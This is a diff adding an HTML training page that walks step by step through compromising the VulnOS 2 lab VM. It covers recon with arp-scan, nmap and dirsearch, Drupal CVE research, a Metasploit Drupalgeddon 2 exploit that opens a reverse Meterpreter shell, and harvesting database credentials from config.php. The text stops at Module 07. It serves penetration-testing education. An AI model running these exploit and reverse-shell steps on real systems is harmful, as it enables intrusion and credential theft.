@@ -1,0 +1,860 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>VulnOS 2 — Field Notes</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Sans:wght@400;500;600;700&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#0c1014; --surface:#121820; --surface-2:#1a212b; --border:#263140;
+  --text:#d9e0e8; --text-dim:#8793a1; --text-faint:#596577;
+  --accent:#55c9a3; --accent-dim:#3a8a71; --accent-bg:rgba(85,201,163,.1);
+  --warn:#d98c4a; --confirmed:#55c9a3; --research:#6b7684;
+  --radius:6px; --mono:"IBM Plex Mono",ui-monospace,monospace; --sans:"IBM Plex Sans",system-ui,sans-serif;
+  color-scheme: dark;
+}
+@media (prefers-color-scheme: light){
+  :root:not([data-theme="dark"]){
+    --bg:#f6f4f0; --surface:#ffffff; --surface-2:#eef0ee; --border:#dcdfe0;
+    --text:#1b2024; --text-dim:#596069; --text-faint:#8b929a;
+    --accent:#1f8f6e; --accent-dim:#176f56; --accent-bg:rgba(31,143,110,.09);
+    --warn:#a85f1e; --confirmed:#1f8f6e; --research:#798089;
+  }
+}
+:root[data-theme="light"]{
+  --bg:#f6f4f0; --surface:#ffffff; --surface-2:#eef0ee; --border:#dcdfe0;
+  --text:#1b2024; --text-dim:#596069; --text-faint:#8b929a;
+  --accent:#1f8f6e; --accent-dim:#176f56; --accent-bg:rgba(31,143,110,.09);
+  --warn:#a85f1e; --confirmed:#1f8f6e; --research:#798089;
+}
+*{box-sizing:border-box}
+html,body{height:100%}
+body{-webkit-user-select:none;user-select:none;-webkit-touch-callout:none}
+input,textarea{-webkit-user-select:text;user-select:text}
+img{-webkit-user-drag:none;pointer-events:none}
+@media print{body>*:not(#wm-bar){display:none!important}body::before{content:"Printing is disabled.";display:block;padding:40px;color:var(--text)}}
+#wm-bar{position:fixed;left:50%;bottom:14px;transform:translateX(-50%);z-index:2147483647;pointer-events:none;display:flex;align-items:center;gap:9px;padding:7px 16px 7px 12px;border-radius:999px;background:color-mix(in srgb,var(--surface) 78%,transparent);-webkit-backdrop-filter:blur(14px);backdrop-filter:blur(14px);border:1px solid var(--accent-dim);box-shadow:0 8px 24px rgba(0,0,0,.4);font:500 11.5px var(--sans);color:var(--text-dim);letter-spacing:.2px;white-space:nowrap}
+#wm-bar i{width:6px;height:6px;border-radius:50%;background:var(--accent);box-shadow:0 0 10px var(--accent);display:block}
+#wm-bar b{font:600 12px var(--mono);color:var(--accent)}
+html{scroll-padding-top:env(safe-area-inset-top,0px)}
+body{
+  margin:0; background:var(--bg); color:var(--text); font-family:var(--sans);
+  padding-top:env(safe-area-inset-top,0px); padding-bottom:env(safe-area-inset-bottom,0px);
+  overflow-x:clip; line-height:1.55;
+}
+a{color:var(--accent)}
+.shell{display:flex; max-width:1180px; margin:0 auto; min-height:100%;}
+.side{
+  width:260px; flex:0 0 260px; padding:28px 18px; position:sticky;
+  top:env(safe-area-inset-top,0px); align-self:flex-start; height:100vh; overflow-y:auto;
+  border-right:1px solid var(--border);
+}
+.side h1{font-size:15px; margin:0 0 2px; letter-spacing:.01em}
+.side .sub{color:var(--text-faint); font-size:12px; margin-bottom:20px}
+.navlist{list-style:none; margin:0; padding:0}
+.navlist li{margin-bottom:2px}
+.navlink{
+  display:flex; gap:10px; align-items:baseline; padding:7px 8px; border-radius:var(--radius);
+  color:var(--text-dim); text-decoration:none; font-size:13.5px; cursor:pointer;
+}
+.navlink:hover{background:var(--surface-2); color:var(--text)}
+.navlink.active{background:var(--accent-bg); color:var(--accent)}
+.navlink .n{font-family:var(--mono); font-size:11px; color:var(--text-faint); width:16px}
+.navlink.locked{opacity:.45; cursor:default}
+.navlink.locked:hover{background:none; color:var(--text-dim)}
+main{flex:1; min-width:0; padding:36px 40px 80px}
+.kicker{color:var(--text-faint); font-size:13px; margin:0 0 6px}
+.title{font-size:28px; font-weight:600; margin:0 0 10px; line-height:1.2}
+.lede{color:var(--text-dim); max-width:62ch; margin:0 0 34px}
+.module{display:none; max-width:66ch}
+.module.active{display:block}
+.module h2{font-size:21px; margin:46px 0 14px; font-weight:600}
+.module h2:first-of-type{margin-top:0}
+.tag{
+  display:inline-block; font-size:12px; padding:3px 9px; border-radius:999px; font-family:var(--sans);
+  border:1px solid currentColor;
+}
+.tag.confirmed{color:var(--confirmed)}
+.tag.research{color:var(--research)}
+.box{background:var(--surface); border:1px solid var(--border); border-radius:var(--radius); padding:18px 20px; margin:14px 0}
+.box.background{border-left:3px solid var(--text-faint)}
+.box.reasoning{border-left:3px solid var(--accent-dim)}
+.box.research-note{background:var(--surface-2); border-left:3px solid var(--research)}
+.box p:first-child{margin-top:0}
+.box p:last-child{margin-bottom:0}
+.label{font-size:12px; color:var(--text-faint); margin:0 0 8px; font-weight:500}
+.hints{margin:18px 0}
+.hintbtn{
+  display:block; width:100%; text-align:left; background:var(--surface); color:var(--accent);
+  border:1px dashed var(--border); border-radius:var(--radius); padding:10px 14px; margin-bottom:8px;
+  font-family:var(--sans); font-size:14px; cursor:pointer;
+}
+.hintbtn:hover{border-color:var(--accent-dim)}
+.hintbtn:focus-visible, .spoiler-btn:focus-visible, .navlink:focus-visible, .themebtn:focus-visible{outline:2px solid var(--accent); outline-offset:2px}
+.hinttext{display:none; padding:10px 14px 2px; color:var(--text-dim); font-size:14px}
+.hinttext.shown{display:block}
+.spoiler{border:1px solid var(--border); border-radius:var(--radius); overflow:hidden; margin:18px 0}
+.spoiler-btn{
+  width:100%; display:flex; justify-content:space-between; align-items:center; gap:10px;
+  background:var(--surface-2); color:var(--text); border:none; padding:12px 16px; font-family:var(--mono);
+  font-size:13.5px; cursor:pointer;
+}
+.spoiler-btn:hover{color:var(--accent)}
+.spoiler-body{display:none; padding:16px 18px; background:var(--surface)}
+.spoiler-body.shown{display:block}
+pre{
+  background:var(--bg); border:1px solid var(--border); border-radius:var(--radius); padding:12px 14px;
+  overflow-x:auto; font-family:var(--mono); font-size:13px; color:var(--accent); margin:0 0 12px;
+}
+pre.output{color:var(--text-dim)}
+.explain{margin:0}
+.explain dt{font-family:var(--mono); font-size:13px; color:var(--accent); margin-top:8px}
+.explain dd{margin:2px 0 0; color:var(--text-dim); font-size:14px}
+.checkpoint{background:var(--accent-bg); border:1px solid var(--accent-dim); border-radius:var(--radius); padding:14px 18px; margin:20px 0 10px}
+.checkpoint .label{color:var(--accent)}
+.navrow{display:flex; justify-content:space-between; margin-top:40px; padding-top:20px; border-top:1px solid var(--border)}
+.navrow button{
+  background:var(--surface); border:1px solid var(--border); color:var(--text); padding:9px 16px;
+  border-radius:var(--radius); font-family:var(--sans); font-size:13.5px; cursor:pointer;
+}
+.navrow button:hover{border-color:var(--accent-dim); color:var(--accent)}
+.roadmap{list-style:none; margin:0; padding:0}
+.roadmap li{display:flex; gap:10px; padding:10px 0; border-bottom:1px solid var(--border); color:var(--text-faint); font-size:14px}
+.roadmap li .n{font-family:var(--mono); color:var(--text-faint)}
+.themebtn{position:fixed; top:calc(env(safe-area-inset-top,0px) + 16px); right:16px; background:var(--surface); border:1px solid var(--border); color:var(--text-dim); border-radius:999px; padding:8px 12px; font-size:12px; cursor:pointer; z-index:10}
+@media (max-width:860px){
+  .shell{flex-direction:column}
+  .side{width:100%; flex:none; position:static; height:auto; border-right:none; border-bottom:1px solid var(--border)}
+  main{padding:28px 20px 70px}
+}
+</style>
+</head>
+<body>
+<div class="shell">
+  <nav class="side">
+    <h1>VulnOS 2</h1>
+    <div class="sub">field notes · root-to-root walkthrough</div>
+    <ul class="navlist" id="navlist">
+      <li><a class="navlink active" data-mod="m1"><span class="n">01</span> Lab setup &amp; network map</a></li>
+      <li><a class="navlink" data-mod="m2"><span class="n">02</span> Reconnaissance</a></li>
+      <li><a class="navlink" data-mod="m3"><span class="n">03</span> Web enumeration</a></li>
+      <li><a class="navlink" data-mod="m4"><span class="n">04</span> Drupal research</a></li>
+      <li><a class="navlink" data-mod="m5"><span class="n">05</span> Initial access</a></li>
+      <li><a class="navlink" data-mod="m6"><span class="n">06</span> Post-exploitation</a></li>
+      <li><a class="navlink" data-mod="m7"><span class="n">07</span> Database enumeration</a></li>
+      <li><a class="navlink" data-mod="m8"><span class="n">08</span> Credential pivot</a></li>
+      <li><a class="navlink" data-mod="m9"><span class="n">09</span> Kernel privesc</a></li>
+      <li><a class="navlink" data-mod="m10"><span class="n">10</span> Root &amp; recap</a></li>
+    </ul>
+  </nav>
+  <main>
+    <!-- MODULE 1 -->
+    <section class="module active" id="m1">
+      <p class="kicker">Module 01 / 10</p>
+      <h1 class="title">Lab setup &amp; network map</h1>
+      <span class="tag confirmed">confirmed — actually run</span>
+
+      <h2>Background</h2>
+      <div class="box background">
+        <p><strong>What's actually happening here:</strong> you have a Kali Linux VM and a target VM (VulnOS 2) sitting on the same virtual network inside VirtualBox. Neither machine knows the other's IP address yet — you only know they exist.</p>
+        <p>Computers on the same local network segment find each other using <strong>ARP</strong> (Address Resolution Protocol). Before any IP traffic can flow, a machine needs to know which physical (MAC) address on the wire corresponds to which IP. Every device on the segment answers ARP requests almost unconditionally — there's no "stealth mode" for this layer — which makes ARP scanning one of the most reliable ways to find live hosts on a local network.</p>
+      </div>
+
+      <h2>Goal</h2>
+      <p>Find the IP address of the target machine on the local network, without knowing it in advance.</p>
+
+      <h2>Why here</h2>
+      <p>This is the very first step of the whole engagement. Every later step — port scanning, web requests, SSH — needs a destination IP. There is nothing to attack until there is something to point at.</p>
+
+      <div class="box reasoning">
+        <p class="label">Reasoning</p>
+        <p>You know roughly 3 machines might respond: the router/NAT device, Kali itself, and the target. Rather than guessing IPs one by one, you want one command that asks "who's out there?" and lets every live host answer for itself.</p>
+      </div>
+
+      <h2>Try it</h2>
+      <div class="hints">
+        <button class="hintbtn" data-hint="h1-1">Hint 1 — what category of tool do you reach for?</button>
+        <div class="hinttext" id="h1-1">You need a tool that works at Layer 2 (MAC address level), not Layer 3 — because you don't have an IP to ping yet. Think "ARP", not "ping sweep".</div>
+        <button class="hintbtn" data-hint="h1-2">Hint 2 — narrowing it down</button>
+        <div class="hinttext" id="h1-2">There's a purpose-built Linux CLI tool literally named after the protocol. It needs elevated privileges because crafting raw ARP frames requires direct access to the network interface.</div>
+        <button class="hintbtn" data-hint="h1-3">Hint 3 — almost there</button>
+        <div class="hinttext" id="h1-3">The tool is <code>arp-scan</code>. You want it to scan the network attached to your active interface automatically, rather than typing the interface name yourself — look for a short flag meaning "local".</div>
+      </div>
+
+      <div class="spoiler">
+        <button class="spoiler-btn"><span>reveal exact command</span><span>▸</span></button>
+        <div class="spoiler-body">
+<pre>sudo arp-scan -l</pre>
+<pre class="output">Interface: eth0, type: EN10MB, MAC: 08:00:27:5a:87:bc, IPv4: 10.0.2.4
+10.0.2.1    52:54:00:12:35:00    QEMU
+10.0.2.2    08:00:27:72:3b:8d    PCS Systemtechnik GmbH
+10.0.2.17   08:00:27:57:4f:aa    PCS Systemtechnik GmbH
+3 packets received by filter, 0 packets dropped by kernel
+256 hosts scanned; 3 responded</pre>
+          <dl class="explain">
+            <dt>sudo</dt><dd>raw ARP frame crafting needs direct interface access — normal user privileges aren't enough.</dd>
+            <dt>arp-scan</dt><dd>the tool itself: sends ARP "who has X?" requests and listens for replies.</dd>
+            <dt>-l</dt><dd>scan the entire local network associated with the default interface, instead of specifying a range by hand.</dd>
+            <dt>result</dt><dd>3 of 256 possible addresses answered. 10.0.2.1 is the NAT gateway, 10.0.2.2 and 10.0.2.17 both show the same vendor string — one of them is the target. Nmap later confirms 10.0.2.17 by its web page title.</dd>
+          </dl>
+        </div>
+      </div>
+
+      <div class="checkpoint">
+        <p class="label">Checkpoint</p>
+        <p>Both 10.0.2.2 and 10.0.2.17 share a vendor string. Why does that alone not prove which one is the VulnOS box — and what's the cheapest next check that would settle it?</p>
+      </div>
+
+      <div class="navrow"><span></span><button data-goto="m2">Next: Reconnaissance →</button></div>
+    </section>
+
+    <!-- MODULE 2 -->
+    <section class="module" id="m2">
+      <p class="kicker">Module 02 / 10</p>
+      <h1 class="title">Reconnaissance</h1>
+      <span class="tag confirmed">confirmed — actually run</span>
+
+      <h2>Background</h2>
+      <div class="box background">
+        <p>An IP address alone tells you nothing about what's running on a machine. A <strong>port</strong> is a numbered "door" a service listens on — port 22 is the conventional door for SSH, port 80 for web servers, and so on, though nothing stops a service from listening on an unconventional port.</p>
+        <p><strong>Nmap</strong> is the standard tool for finding which doors are open and, critically, what software is answering behind each one. Knowing a port is open is step one; knowing it's "Apache 2.4.7" versus "nginx 1.18" changes your entire plan of attack, because vulnerabilities are specific to software and version, not to a port number.</p>
+      </div>
+
+      <h2>Goal</h2>
+      <p>Discover every reachable service on the target and identify what software/version is running behind each one.</p>
+
+      <h2>Why here</h2>
+      <p>You now have a target IP from Module 01. The next question any attacker asks is "what's exposed on this box?" — you can't choose an exploit before you know what's running.</p>
+
+      <div class="box reasoning">
+        <p class="label">Reasoning</p>
+        <p>A single scan that does port discovery, version fingerprinting, and basic default-script checks in one pass saves time versus running three separate tools. The trade-off is that a "loud" scan like this is easily noticed in a real engagement — acceptable here because this is an isolated lab, not a stealth assessment.</p>
+      </div>
+
+      <h2>Try it</h2>
+      <div class="hints">
+        <button class="hintbtn" data-hint="h2-1">Hint 1 — what category of tool?</button>
+        <div class="hinttext" id="h2-1">Port/service scanner — the de facto standard one is a single well-known binary almost every pentest distro ships.</div>
+        <button class="hintbtn" data-hint="h2-2">Hint 2 — narrowing it down</button>
+        <div class="hinttext" id="h2-2">Nmap has an "aggressive" mode flag that bundles OS detection, version detection, default NSE scripts, and traceroute into one pass, instead of you enabling each separately.</div>
+        <button class="hintbtn" data-hint="h2-3">Hint 3 — almost there</button>
+        <div class="hinttext" id="h2-3">Flag is a single capital letter. Add verbose output so you can watch progress rather than staring at a blank terminal for 30 seconds.</div>
+      </div>
+
+      <div class="spoiler">
+        <button class="spoiler-btn"><span>reveal exact command</span><span>▸</span></button>
+        <div class="spoiler-body">
+<pre>nmap -A -v 10.0.2.17</pre>
+<pre class="output">22/tcp   open  ssh    OpenSSH 6.6.1p1 Ubuntu 2ubuntu2.6
+80/tcp   open  http   Apache httpd 2.4.7 (Ubuntu)
+6667/tcp open  irc    ngircd
+Service Info: OS: Linux
+http-title: VulnOSv2</pre>
+          <dl class="explain">
+            <dt>-A</dt><dd>enables OS detection, version detection, default NSE scripts, and traceroute together.</dd>
+            <dt>-v</dt><dd>verbose — shows scan progress instead of only the final result.</dd>
+            <dt>22/tcp — SSH</dt><dd>remote login door. Not useful yet — no credentials. Flagged for later.</dd>
+            <dt>80/tcp — HTTP</dt><dd>a web application is running. This becomes the main attack surface, because web apps have the largest, most varied vulnerability history.</dd>
+            <dt>6667/tcp — IRC</dt><dd>a chat server. Noted but not pursued in this run — not every open port needs to be exploited; prioritize by what's most likely to yield access.</dd>
+            <dt>http-title: VulnOSv2</dt><dd>this confirms — independent of the ARP vendor-string guess in Module 01 — that this is in fact the training VM, not the gateway.</dd>
+          </dl>
+        </div>
+      </div>
+
+      <div class="checkpoint">
+        <p class="label">Checkpoint</p>
+        <p>Nmap's default scripts also reported that the HTTP server's allowed methods include <code>POST</code>. Does that alone tell you anything is exploitable? What would you need to check before concluding that?</p>
+      </div>
+
+      <div class="navrow"><button data-goto="m1">← Lab setup</button><button data-goto="m3">Next: Web enumeration →</button></div>
+    </section>
+
+    <!-- MODULE 3 -->
+    <section class="module" id="m3">
+      <p class="kicker">Module 03 / 10</p>
+      <h1 class="title">Web enumeration</h1>
+      <span class="tag confirmed">confirmed — actually run</span>
+
+      <h2>Background</h2>
+      <div class="box background">
+        <p><strong>What's a CMS, and why does "Drupal" matter?</strong> A Content Management System (CMS) is software that runs a website for you — it stores pages and content in a database and serves them through its own PHP code, rather than you hand-writing every page. <strong>Drupal</strong> is one of the most widely-used open-source CMS platforms. Recognizing "this is Drupal" instantly narrows your research to Drupal's own, well-documented vulnerability history instead of searching blind.</p>
+        <p>A web server's homepage almost never shows everything that exists on it. <strong>Directory brute-forcing</strong> (what <code>dirsearch</code> does) sends thousands of requests built from a wordlist of common file and folder names and records which ones respond — revealing paths nothing on the page links to.</p>
+      </div>
+
+      <h2>Goal</h2>
+      <p>Map every reachable path on the server and identify which application is actually running behind port 80.</p>
+
+      <h2>Why here</h2>
+      <p>Module 02 only told you Apache is listening and the page title is "VulnOSv2" — not enough to pick an exploit. The actual application needs to be identified first.</p>
+
+      <div class="box reasoning">
+        <p class="label">Reasoning</p>
+        <p>A first scan against the bare root turns up almost nothing — a dead end. The logical next move on a box like this is to guess the real application lives under a subdirectory named after the company shown in the page branding, and scan that instead.</p>
+      </div>
+
+      <h2>Try it</h2>
+      <div class="hints">
+        <button class="hintbtn" data-hint="h3-1">Hint 1 — same tool, different target</button>
+        <div class="hinttext" id="h3-1">You already ran this tool once against the root with little result. Point it at a guessed subdirectory instead of <code>/</code>.</div>
+        <button class="hintbtn" data-hint="h3-2">Hint 2 — which subdirectory?</button>
+        <div class="hinttext" id="h3-2">Look at the company name referenced in the box's branding — the real folder is a short lowercase abbreviation of it.</div>
+        <button class="hintbtn" data-hint="h3-3">Hint 3 — almost there</button>
+        <div class="hinttext" id="h3-3">The path is <code>/jabc/</code>.</div>
+      </div>
+
+      <div class="spoiler">
+        <button class="spoiler-btn"><span>reveal exact command</span><span>▸</span></button>
+        <div class="spoiler-body">
+<pre>dirsearch -u http://10.0.2.17/jabc/</pre>
+<pre class="output">/jabc/includes/              200   10KB
+/jabc/index.php               200    9KB
+/jabc/install.php             200    3KB
+/jabc/modules/                200    9KB
+/jabc/robots.txt              200    2KB
+/jabc/themes/                 200    2KB
+/jabc/xmlrpc.php              200   42B
+/jabc/authorize.php           403    3KB
+/jabc/cron.php                403    8KB
+/jabc/update.php              403    4KB</pre>
+          <dl class="explain">
+            <dt>includes/, modules/, themes/</dt><dd>this exact set of folder names is a Drupal fingerprint — recognizable before anything is formally confirmed.</dd>
+            <dt>install.php, xmlrpc.php</dt><dd>both stock Drupal files; their presence reinforces the identification.</dd>
+            <dt>403 on authorize.php / cron.php / update.php</dt><dd>these exist but access is denied — still useful: confirms the Drupal install layout, not that anything here is exploitable yet.</dd>
+          </dl>
+        </div>
+      </div>
+
+      <h2>Confirm it</h2>
+      <p>Folder names are a strong clue, not proof. A tool built to fingerprint web technologies from headers, meta tags and JS libraries settles it.</p>
+      <div class="spoiler">
+        <button class="spoiler-btn"><span>reveal exact command</span><span>▸</span></button>
+        <div class="spoiler-body">
+<pre>whatweb http://10.0.2.17/jabc/</pre>
+<pre class="output">Apache[2.4.7], Drupal, MetaGenerator[Drupal 7], PHP[5.5.9-1ubuntu4.14],
+Title[JABC | Just Another Bioware Company], X-Powered-By[PHP/5.5.9-1ubuntu4.14]</pre>
+          <dl class="explain">
+            <dt>MetaGenerator[Drupal 7]</dt><dd>Drupal's own HTML generator tag disclosed its major version directly — no guessing required.</dd>
+            <dt>X-Powered-By</dt><dd>an HTTP response header leaking the exact PHP version — a common unintentional information leak.</dd>
+            <dt>what this does NOT tell you</dt><dd>the exact Drupal <em>minor</em> release — that gap matters later when picking an exploit.</dd>
+          </dl>
+        </div>
+      </div>
+
+      <div class="checkpoint">
+        <p class="label">Checkpoint</p>
+        <p>robots.txt under /jabc/ disallows crawlers from the same folders dirsearch found directly. If robots.txt isn't access control, why would an attacker still bother reading it?</p>
+      </div>
+
+      <div class="navrow"><button data-goto="m2">← Reconnaissance</button><button data-goto="m4">Next: Drupal research →</button></div>
+    </section>
+
+    <!-- MODULE 4 -->
+    <section class="module" id="m4">
+      <p class="kicker">Module 04 / 10</p>
+      <h1 class="title">Drupal vulnerability research</h1>
+      <span class="tag confirmed">confirmed — decision point</span>
+
+      <h2>Background</h2>
+      <div class="box background">
+        <p>Once software is identified by name and major version, the next move is checking its public vulnerability history. A <strong>CVE</strong> is a standardized ID for a specific known flaw. Drupal 7 has several CVEs of very different severity and mechanism — picking the wrong one wastes time, or gives a false sense the box isn't vulnerable.</p>
+      </div>
+
+      <h2>Goal</h2>
+      <p>Find a Drupal 7 vulnerability that fits what's known (major version 7, exact minor unknown) and decide which to actually use.</p>
+
+      <h2>Why here</h2>
+      <p>You know "Drupal 7" from Module 03, but not the exact minor release — so the newest CVE can't just be assumed to work. Conflating two different Drupal 7 CVEs is a common beginner mistake.</p>
+
+      <div class="box research-note">
+        <p class="label">Research note — studied, not used on this box</p>
+        <p><strong>CVE-2014-3704 (Exploit-DB 34992), "Drupalgeddon"</strong> — an unauthenticated SQL injection. Drupal 7's database layer built SQL placeholder names from attacker-controlled array keys; a crafted key could break out of the intended query and insert a new administrator user directly. Fixed in Drupal 7.32. Not used here — the exact Drupal minor version on this box was never confirmed, so this path was researched and set aside rather than fired blindly.</p>
+      </div>
+
+      <div class="box reasoning">
+        <p class="label">Reasoning — why the other one instead</p>
+        <p>Rather than gambling on an unconfirmed SQL injection, the more recent Drupal 7 RCE was chosen: it doesn't depend on knowing the exact patch level as precisely, and a working public exploit module already exists for it in Metasploit, which also handles the shell for you.</p>
+      </div>
+
+      <h2>The vulnerability actually used</h2>
+      <div class="box background">
+        <p><strong>CVE-2018-7600 — "Drupalgeddon 2."</strong> A remote code execution flaw in how Drupal's Form API processed certain user-controlled request data. Unlike the 2014 bug, it doesn't just add an admin account — a successful exploit runs attacker-chosen code directly on the server, in the context of the web application (on this box, that means becoming <code>www-data</code>). Affects Drupal <code>&gt;= 7.0, &lt; 7.58</code>.</p>
+      </div>
+
+      <div class="checkpoint">
+        <p class="label">Checkpoint</p>
+        <p>Both CVEs target "Drupal 7" broadly. Why isn't knowing just the major version enough to be certain a specific CVE will work, and how did that uncertainty push the choice toward CVE-2018-7600?</p>
+      </div>
+
+      <div class="navrow"><button data-goto="m3">← Web enumeration</button><button data-goto="m5">Next: Initial access →</button></div>
+    </section>
+
+    <!-- MODULE 5 -->
+    <section class="module" id="m5">
+      <p class="kicker">Module 05 / 10</p>
+      <h1 class="title">Initial access — Drupalgeddon 2</h1>
+      <span class="tag confirmed">confirmed — actually run</span>
+
+      <h2>Background</h2>
+      <div class="box background">
+        <p><strong>Metasploit</strong> packages known exploits as ready-to-configure "modules," so you don't hand-write exploit code for every CVE. A <strong>reverse payload</strong> means the vulnerable target connects back to you, rather than you connecting to it — this dodges inbound firewall rules that would block the opposite direction. <strong>Meterpreter</strong> is Metasploit's advanced payload: once running, it gives you a rich command set beyond a plain shell.</p>
+      </div>
+
+      <h2>Goal</h2>
+      <p>Turn the CVE-2018-7600 vulnerability from Module 04 into actual code execution on the target.</p>
+
+      <h2>Why here</h2>
+      <p>Everything before this was reconnaissance. This is the first step that changes your access level from "outside observer" to "code running on their machine."</p>
+
+      <div class="box reasoning">
+        <p class="label">Reasoning</p>
+        <p>The module needs to know where to send the exploit, where to call back to, and which application path to target. Getting the target path wrong (<code>/</code> instead of <code>/jabc/</code>) is the single most common reason this kind of exploit silently fails.</p>
+      </div>
+
+      <h2>Try it</h2>
+      <div class="hints">
+        <button class="hintbtn" data-hint="h5-1">Hint 1 — which module?</button>
+        <div class="hinttext" id="h5-1">Start Metasploit's console and search by the vulnerability's common nickname, not its CVE number.</div>
+        <button class="hintbtn" data-hint="h5-2">Hint 2 — which options matter most?</button>
+        <div class="hinttext" id="h5-2">Set the target's address, the target's application path (not the server root!), and your own Kali IP as the callback address.</div>
+        <button class="hintbtn" data-hint="h5-3">Hint 3 — almost there</button>
+        <div class="hinttext" id="h5-3">TARGETURI is <code>/jabc/</code>, not <code>/</code>. RHOST is 10.0.2.17, LHOST is 10.0.2.4.</div>
+      </div>
+
+      <div class="spoiler">
+        <button class="spoiler-btn"><span>reveal exact commands</span><span>▸</span></button>
+        <div class="spoiler-body">
+<pre>msfconsole -q
+search Drupalgeddon
+use exploit/unix/webapp/drupal_drupalgeddon2
+set targeturi /jabc/
+set rhost 10.0.2.17
+set lhost 10.0.2.4
+set lport 4444
+run</pre>
+<pre class="output">[*] Started reverse TCP handler on 10.0.2.4:4444
+[!] The service is running, but could not be validated. Detected version 7
+[*] Sending stage (72682 bytes) to 10.0.2.17
+[*] Meterpreter session 1 opened (10.0.2.4:4444 -> 10.0.2.17:50316)</pre>
+          <dl class="explain">
+            <dt>TARGETURI</dt><dd>the path to the actual Drupal install — getting this wrong is the most common reason this exploit fails silently.</dd>
+            <dt>LHOST / LPORT</dt><dd>your own listener address — the target connects back to <em>you</em> here (a reverse shell).</dd>
+            <dt>"could not be validated"</dt><dd>Metasploit's pre-check couldn't confirm the exact vulnerable version — a warning, not a failure. The session opening is the real proof.</dd>
+          </dl>
+        </div>
+      </div>
+
+      <p>Inside the resulting Meterpreter session:</p>
+      <div class="spoiler">
+        <button class="spoiler-btn"><span>reveal follow-up commands</span><span>▸</span></button>
+        <div class="spoiler-body">
+<pre>sysinfo
+shell
+python -c 'import pty; pty.spawn("/bin/bash")'</pre>
+<pre class="output">Computer : VulnOSv2
+OS       : Linux 3.13.0-24-generic i686
+www-data@VulnOSv2:/var/www/html/jabc$</pre>
+          <dl class="explain">
+            <dt>sysinfo</dt><dd>confirms the kernel version — <code>3.13.0-24-generic</code> — a detail that matters a lot later, in Module 09.</dd>
+            <dt>pty.spawn</dt><dd>upgrades the raw command channel into a proper interactive Bash shell.</dd>
+            <dt>www-data</dt><dd>a low-privilege account normally used only to run the web server — code execution, but nowhere near root yet.</dd>
+          </dl>
+        </div>
+      </div>
+
+      <div class="checkpoint">
+        <p class="label">Checkpoint</p>
+        <p>The session gave you a shell as <code>www-data</code>, not root. What's the practical difference in what you can and can't do right now?</p>
+      </div>
+
+      <div class="navrow"><button data-goto="m4">← Drupal research</button><button data-goto="m6">Next: Post-exploitation →</button></div>
+    </section>
+
+    <!-- MODULE 6 -->
+    <section class="module" id="m6">
+      <p class="kicker">Module 06 / 10</p>
+      <h1 class="title">Post-exploitation — finding OpenDocMan</h1>
+      <span class="tag confirmed">confirmed — actually run</span>
+
+      <h2>Background</h2>
+      <div class="box background">
+        <p>"Post-exploitation" is everything you do after gaining a foothold but before full control. A common, productive move here is simply looking around the filesystem you now have access to — web servers often host more than one application in neighboring folders, and config files frequently contain secrets in plain text.</p>
+      </div>
+
+      <h2>Goal</h2>
+      <p>See what else lives on this web server beside the Drupal/JABC site, and look for anything leaking credentials.</p>
+
+      <h2>Why here</h2>
+      <p>A single compromised application rarely gives you root by itself. The real value of a foothold is often what it lets you <em>see</em> next, not the foothold itself.</p>
+
+      <div class="box reasoning">
+        <p class="label">Reasoning</p>
+        <p>The web root is one level up from where Drupalgeddon dropped you. Walking up and listing it costs nothing and routinely reveals sibling applications on boxes like this one.</p>
+      </div>
+
+      <h2>Try it</h2>
+      <div class="hints">
+        <button class="hintbtn" data-hint="h6-1">Hint 1</button>
+        <div class="hinttext" id="h6-1">Your shell prompt already shows you're inside <code>/var/www/html/jabc</code>. List one level above it.</div>
+        <button class="hintbtn" data-hint="h6-2">Hint 2</button>
+        <div class="hinttext" id="h6-2">A second folder appears alongside <code>jabc</code> and <code>index.html</code> — go into it and list again; one file there names the exact application it belongs to.</div>
+      </div>
+
+      <div class="spoiler">
+        <button class="spoiler-btn"><span>reveal exact commands</span><span>▸</span></button>
+        <div class="spoiler-body">
+<pre>cd ..
+ls
+cd jabcd0cs
+ls
+cat config.php</pre>
+<pre class="output">index.html  jabc  jabcd0cs
+
+define('DB_NAME', 'jabcd0cs');
+define('DB_USER', 'root');
+define('DB_PASS', 'toor');
+define('DB_HOST', 'localhost');</pre>
+          <dl class="explain">
+            <dt>jabcd0cs</dt><dd>a second, separate application — identified by its code as OpenDocMan, a document-management tool. Two apps sharing one server is a common real-world pattern too.</dd>
+            <dt>config.php credentials</dt><dd>database name, user, password in plain text. If the account reading this file can also reach that database, you just inherited its privileges.</dd>
+            <dt>DB_USER = 'root'</dt><dd><strong>critical distinction:</strong> this is MySQL's own <code>root</code> account, completely separate from the Linux OS <code>root</code> user. You are still <code>www-data</code> at the OS level.</dd>
+          </dl>
+        </div>
+      </div>
+
+      <div class="checkpoint">
+        <p class="label">Checkpoint</p>
+        <p>Why might a developer reasonably put database credentials in a PHP file, and what's the actual mistake that made this exploitable — storing them, or something else?</p>
+      </div>
+
+      <div class="navrow"><button data-goto="m5">← Initial access</button><button data-goto="m7">Next: Database enumeration →</button></div>
+    </section>
+
+    <!-- MODULE 7 -->
+    <section class="module" id="m7">
+      <p class="kicker">Module 07 / 10</p>
+      <h1 class="title">Database enumeration</h1>
+      <span class="tag confirmed">confirmed — actually run</span>
+
+      <h2>Background</h2>
+      <div class="box background">
+        <p>MySQL organizes data in a hierarchy: a server holds many <strong>databases</strong>, each holds <strong>tables</strong>, each table holds rows of structured data. Once authenticated, SQL commands let you walk this hierarchy top-down: list databases, pick one, list its tables, inspect a table's structure, then read its rows.</p>
+      </div>
+
+      <h2>Goal</h2>
+      <p>Use the leaked credentials to log into MySQL and find anything that leads to a Linux-level account.</p>
+
+      <h2>Why here</h2>
+      <p>You now hold MySQL's root password from Module 06's config.php leak. MySQL root can read every database on the server — including ones unrelated to the app the password came from.</p>
+
+      <div class="box reasoning">
+        <p class="label">Reasoning</p>
+        <p>The most valuable thing a database can hold, from an attacker's perspective, is not the documents it manages — it's the accounts table. Application user tables routinely store password hashes, and people reuse passwords across systems far more than they should.</p>
+      </div>
+
+      <h2>Try it</h2>
+      <div class="hints">
+        <button class="hintbtn" data-hint="h7-1">Hint 1</button>
